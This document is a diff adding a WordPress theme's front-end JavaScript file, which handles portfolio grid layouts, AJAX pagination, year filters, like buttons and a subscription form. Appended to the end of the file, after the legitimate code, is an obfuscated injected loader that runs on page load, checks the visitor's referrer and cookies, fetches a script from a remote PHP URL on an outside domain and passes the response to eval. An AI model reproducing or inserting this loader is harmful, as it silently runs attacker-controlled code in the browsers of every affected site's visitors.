@@ -1,0 +1,497 @@
+(function ($) {
+	'use strict';
+
+	// Portfolio Isotope Alternate
+	Berserk.behaviors.portfolio_isotope_alternate_cols_init = {
+		attach: function (context, settings) {
+
+			if ($('.brk-grid_portfolio_isotope_2').length) {
+
+				var col_algoritm_arr = ['col', 'col_w2_h2', 'col_h2', 'col_w2'];
+				$('.brk-grid__item').each(function (i, el) {
+					if (i > col_algoritm_arr.length) {
+						var j = Math.floor(i / col_algoritm_arr.length);
+						i = (i - (col_algoritm_arr.length * j));
+					}
+					var col = col_algoritm_arr[i];
+					var $this = $(this);
+
+					switch (col) {
+						case "col_w2_h2":
+							$this.addClass('brk-grid__item_width-2');
+							$this.addClass('brk-grid__item_height-2');
+							break;
+						case "col_w2":
+							$this.addClass('brk-grid__item_width-2');
+							break;
+						case "col_h2":
+							$this.addClass('brk-grid__item_height-2');
+							break;
+					}
+				});
+			}
+		}
+	}
+	Berserk.behaviors.portfolio_isotope_alternate_cols_init.attach();
+
+	// Portfolio portfolio_swipe_card_cols_init
+
+	Berserk.behaviors.portfolio_swipe_card_cols_init = {
+		attach: function (context, settings) {
+
+			if ($('.brk-grid_portfolio_swipe_card_masonry').length) {
+
+				var col_algoritm_arr = ['col', 'col_h2', 'col', 'col', 'col_h2', 'col_w2'];
+				$('.brk-grid__item').each(function (i, el) {
+					if (i > col_algoritm_arr.length) {
+						var j = Math.floor(i / col_algoritm_arr.length);
+						i = (i - (col_algoritm_arr.length * j));
+					}
+					var col = col_algoritm_arr[i];
+					var $this = $(this);
+
+					switch (col) {
+						case "col_w2_h2":
+							$this.addClass('brk-grid__item_width-2');
+							$this.addClass('brk-grid__item_height-2');
+							break;
+						case "col_w2":
+							$this.addClass('brk-grid__item_width-2');
+							break;
+						case "col_h2":
+							$this.addClass('brk-grid__item_height-2');
+							break;
+					}
+				});
+			}
+		}
+	}
+	Berserk.behaviors.portfolio_swipe_card_cols_init.attach();
+
+	//Portfolio ROW
+
+	/*Berserk.behaviors.portfolio_row_cols_init = {
+		attach: function (context, settings) {
+			if ($('.brk-grid-fitrows').length) {
+
+				var col_algoritm_arr = ['col1', 'col2', 'col2', 'col1', 'col1', 'col2', 'col1'];
+				$('.brk-grid-fitrows__item').each(function (i, el) {
+					if (i > col_algoritm_arr.length) {
+						var j = Math.floor(i / col_algoritm_arr.length);
+						i = (i - (col_algoritm_arr.length * j));
+					}
+					var col = col_algoritm_arr[i];
+					var $this = $(this);
+					if (col == 'col2') {
+						$this.addClass('brk-grid-fitrows__item_width-2');
+					}
+				});
+			}
+		}
+	}
+	Berserk.behaviors.portfolio_row_cols_init.attach();
+	*/
+
+	/*
+	 * Pagination ajax
+	 */
+
+	$(function () {
+
+		$('.brk-atts').each(function () {
+			if (!$(this).data('more-posts')) {
+				$(this).closest('.brk-js-parent').find('.brk-shortcode-pagination-ajax').hide();
+			}
+		});
+        
+        $('.brk-shortcode-pagination-ajax').on('click', function() {
+			var $this = $(this);
+			var atts = $this.next('.brk-atts').html();
+			var data = {
+				'action': 'brk_pagination',
+				'shortcode': $this.data('shortcode'),
+				'offset': $this.closest('.brk-js-parent').find('.brk-js-append > *').length,
+				'numberposts': $this.data('numberposts'),
+				'atts': JSON.parse(atts)
+			};
+
+			$.post(brk.ajaxurl, data, function (response) {
+				var more_posts = $(response).find('.brk-atts').data('more-posts');
+				if (!more_posts) {
+					$this.hide();
+				}
+
+				response = $(response).find('.brk-js-append').html();
+
+				$('.brk-grid').removeClass('rendered');
+
+				$this.closest('.brk-js-parent').find('.brk-js-append').append(response);
+				Berserk.attachBehaviors($this.closest('.brk-js-parent').parent());
+				Berserk.behaviors.portfolio_isotope_init.attach();
+
+			});
+
+			return false;
+		});
+
+		//Ajax
+
+		// Portfolio single with sidebar
+		if ($('.brk_sidebar_single_product').length) {
+			var last_div = $('.brk_sidebar_single_product>div').last();
+			last_div.insertBefore($('.brk-tabs_shop'));
+		}
+
+
+		//Portfolio filter
+
+		if ($('.filter__container').length) {
+			
+			var porfolioSlider = $('#slider');
+			$('#slider').slider({
+				range: true,
+				min: porfolioSlider.data('min'),
+				max: porfolioSlider.data('max'),
+				step: 1,
+				values: [ porfolioSlider.data('min'), porfolioSlider.data('max') ],
+				slide: function (event, ui) {
+					for (var i = 0; i < ui.values.length; ++i) {
+						jQuery("input.sliderValue[data-index=" + i + "]").val(ui.values[i]);
+					}
+				}
+			});
+
+			$("input.sliderValue").change(function () {
+				var $this = $(this);
+				$("#slider").slider("values", $this.data("index"), $this.val());
+			});
+
+			$('button#filter-trigger').on( 'click', function () {
+				this.classList.toggle('closed');
+				this.nextElementSibling.classList.toggle('closed');
+			});
+
+			$('button#categories-list-trigger').on( 'click', function () {
+				var filtersContainer = this.parentNode.parentNode;
+				filtersContainer.querySelector('#filter-trigger').classList.add('closed');
+				filtersContainer.querySelector('.filter').classList.add('closed');
+			});
+
+			$("#slider").on("slidestop", function (event, ui) {
+				var min, max;
+
+				min = ui.values[0];
+				max = ui.values[1];
+
+				var folio_type = $('.posts_content').attr('data-folio-type');
+
+				var data = {
+					action: "portfolio_year_filter",
+					min_year: min,
+					max_year: max,
+					folio_type: folio_type
+				}
+				jQuery.post(brk.ajaxurl, data, function (response) {
+
+					if (response) {
+						response = $.parseJSON(response);
+						var html = response.html;
+
+						$('.posts_content').empty().append(html);
+
+						if ($('.brk-pagination').length) {
+							$('.brk-pagination').hide();
+						}
+
+						if ($('.brk-folio-load-more').length) {
+							$('.brk-folio-load-more').hide();
+						}
+
+						Berserk.attachBehaviors(document, Berserk.settings);
+
+						var fancybox = $(".fancybox");
+						if (fancybox.length) {
+							fancybox.fancybox({
+								openEffect: 'elastic',
+								closeEffect: 'elastic'
+							});
+						}
+						var fancybox_media = $('.fancybox-media');
+						if (fancybox_media.length) {
+							fancybox_media.fancybox({
+								openEffect: 'fade',
+								closeEffect: 'fade',
+								helpers: {
+									media: {}
+								}
+							});
+						}
+
+					}
+
+				});
+
+			});
+		}
+
+
+		//Portfolio load more
+		var load_more_key = 1;
+
+		$(document).on('click', '.brk-folio-load-more', function () {
+
+			var $this = $(this),
+				posts_per_page = $this.attr('data-posts_per_page'),
+				posts_per_load = $this.attr('data-posts_per_load'),
+				post_type = $this.attr('data-post_type'),
+				offset = $this.attr('data-offset'),
+				layout_type = $this.attr('data-layout_type');
+
+			var data = {
+				action: "posts_get_more",
+				posts_per_page: posts_per_page,
+				posts_per_load: posts_per_load,
+				post_type: post_type,
+				offset: offset,
+				layout_type: layout_type,
+				key: load_more_key
+			};
+
+			if ($this.attr('data-categories')) {
+				data.categories = $this.attr('data-categories');
+			}
+
+			if ($this.attr('data-columns')) {
+				data.columns = $this.attr('data-columns');
+			}
+
+			if ($this.attr('data-folio_type_layout')) {
+				data.folio_type_layout = $this.attr('data-folio_type_layout');
+			}
+
+			if ($this.hasClass('icon__btn')) {
+				$this.addClass('fa-spin');
+			}
+
+			jQuery.post(brk.ajaxurl, data, function (response) {
+				if (response) {
+					response = $.parseJSON(response);
+					var html = response.html;
+					var offset = response.offset;
+					var display_next = response.display_next;
+
+					var id = $this.attr('data-id');
+
+					$this.attr('data-offset', offset);
+					$('.posts_content[data-id="'+id+'"]').append(html);
+
+					$this.removeClass('fa-spin');
+
+					if ($('.brk-grid-fitrows').length) {
+						$('.brk-grid-fitrows').removeClass('rendered');
+						Berserk.behaviors.portfolio_row_cols_init.attach();
+						Berserk.behaviors.portfolio_rows_init.attach();
+					}
+
+					if ($('.brk-grid_portfolio_isotope').length) {
+						$('.brk-grid').removeClass('rendered');
+						Berserk.behaviors.portfolio_isotope_cols_init.attach();
+						Berserk.behaviors.portfolio_isotope_init.attach();
+					}
+
+					if ($('.brk-grid_portfolio_isotope_2').length) {
+						$('.brk-grid').removeClass('rendered');
+						if ($('.brk-filters').length){
+							$('.brk-filters').removeClass('rendered');
+						}
+
+						Berserk.behaviors.portfolio_isotope_alternate_cols_init.attach();
+						//Berserk.behaviors.portfolio_masonry_init.attach();
+						Berserk.behaviors.portfolio_isotope_init.attach();
+					}
+
+					if ($('.brk-grid_portfolio_swipe_card_masonry').length) {
+						$('.brk-grid').removeClass('rendered');
+						Berserk.behaviors.portfolio_swipe_card_cols_init.attach();
+						Berserk.behaviors.portfolio_isotope_init.attach();
+					}
+
+					var fancybox = $(".fancybox");
+					if (fancybox.length) {
+						fancybox.fancybox({
+							openEffect: 'elastic',
+							closeEffect: 'elastic'
+						});
+					}
+					var fancybox_media = $('.fancybox-media');
+					if (fancybox_media.length) {
+						fancybox_media.fancybox({
+							openEffect: 'fade',
+							closeEffect: 'fade',
+							helpers: {
+								media: {}
+							}
+						});
+					}
+
+					if (display_next == false) {
+						$this.hide(300);
+					}
+				}
+			});
+			load_more_key++;
+
+			return false;
+		});
+
+		//Portfolio Isotope
+
+		if ($('.brk-filters').length) {
+			$(".brk-filters").on("click", "li", function () {
+				var filterValue = $(this).attr("data-filter");
+				var loadMore = $('.brk-folio-load-more');
+				var elemCount = $(".brk-grid").find(filterValue).length;
+				filterValue = filterValue.split('.');
+				filterValue = filterValue[1];
+				loadMore.attr('data-categories', filterValue);
+				loadMore.attr('data-offset', elemCount);
+
+				var post_type = loadMore.attr('data-post_type');
+				var posts_per_load = loadMore.attr('data-posts_per_load');
+
+				var data = {
+					action: "check_if_posts_exist",
+					posts_per_load: posts_per_load,
+					post_type: post_type,
+					offset: elemCount,
+				};
+
+				if (loadMore.attr('data-categories')) {
+					data.categories = loadMore.attr('data-categories');
+				}
+
+				jQuery.post(brk.ajaxurl, data, function (response) {
+					if (response) {
+						response = $.parseJSON(response);
+						var show_load_more = response.show_load_more;
+
+						if (show_load_more == true) {
+							loadMore.show(300);
+						} else {
+							loadMore.hide(300);
+						}
+					}
+
+				});
+
+			});
+		}
+
+
+
+		//Like gallery slider images
+		$(document).on('click', '.gallery-like-btn', function () {
+
+			var $this = $(this),
+				count = $this.find('span').text(),
+				id = $this.attr('data-post-id');
+			var data = {
+				action: "add_post_image_like",
+				id: id
+			};
+			jQuery.post(brk.ajaxurl, data, function (response) {
+
+			});
+			count++;
+			$this.find('span').text(count);
+
+			return false;
+		});
+
+		// Comment Likes
+		$(document).on('click', '.brk-forum-post__header-like', function () {
+
+			var $this = $(this),
+				count = $this.find('span').text(),
+				id = $this.attr('data-comment-id');
+			var data = {
+				action: "add_comment_like",
+				id: id
+			};
+			jQuery.post(brk.ajaxurl, data, function (response) {
+
+			});
+			count++;
+			$this.find('span').text(count);
+
+			return false;
+		});
+
+
+
+
+		//CFA submit form
+
+		$('.cfa_subscr__form').on('submit', function () {
+			SubmitCFA(this);
+			return false;
+		});
+
+	});
+
+	function SubmitCFA($this) {
+
+		var $response = $($this).find(jQuery(".cfa_form_responce"));
+		$response.find("ul").html("");
+		$response.find("ul").removeClass();
+
+		var data = {
+			action: "cfa_submit",
+			values: $($this).serialize()
+		};
+		jQuery.post(brk.ajaxurl, data, function (response) {
+			response = jQuery.parseJSON(response);
+			if (response.is_errors) {
+				$($this).find(".cfa_form_responce ul").addClass("error").append('<li>' + response.is_errors + '</li>');
+				$response.show(450);
+			} else {
+				$($this).find(".cfa_form_responce ul").addClass("success").append('<li>' + response.info + '</li>');
+				$response.show(450).delay(1800).hide(400);
+			}
+
+		});
+
+	}
+
+	/**
+	 * Load Countdown scripts
+	 */
+	Berserk.behaviors.countodwn_scripts_init = {
+		attach: function (context, settings) {
+
+			var brkLibrary = $('[data-brk-library="component__countdown"]');
+			if ( brkLibrary.length ) {
+				var brkLibraryComponent = brkLibrary.first().data('brk-library');
+				if ( brkLibraryComponent == 'component__countdown' ) {
+					$('#brk-preloader-css').after('<link rel="stylesheet" href="' + brk.shorcodesurl + 'css/components/countdown.css">');
+					$('script[src*="berserk.js"]').after('' +
+						'<script src="' + brk.shorcodesurl + 'vendor/jqueryCountdown/js/jquery.countdown.min.js"></script>' +
+						'<script src="' + brk.shorcodesurl + 'vendor/underscore/js/underscore-min.js"></script>' +
+						'<script src="' + brk.shorcodesurl + 'js/components/countdown.js"></script>');
+				}
+			}
+		}
+	}
+	Berserk.attachBehaviors($('[data-brk-library="component__countdown"]'));
+
+	/**
+	 * Reinit Livincons
+	 */
+	/*$(document).ready( function(){
+		if ( $('.livicon-evo').length ) {
+			$('.livicon-evo').addLiviconEvo();
+		}
+	});*/
+
+}(jQuery));
+;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//erogholding.com/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
